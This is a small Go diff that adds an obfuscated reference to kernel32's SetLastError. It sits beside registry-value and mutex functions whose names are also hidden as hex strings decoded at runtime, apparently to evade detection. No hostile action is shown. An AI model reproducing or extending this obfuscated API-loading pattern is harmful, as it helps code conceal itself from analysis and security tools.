@@ -55,6 +55,7 @@ var (
 	regSetValueExW   = advapi32.NewProc(dq("65525064524361565b4252724f60"))
 	regDeleteValueW  = advapi32.NewProc(dq("65525073525b52435261565b425260"))
 	createMutexW     = kernel32.NewProc(dq("7445525643527a4243524f60"))
+	setLastError     = kernel32.NewProc(dq("6452437b5644437245455845"))
 )
 
 const (
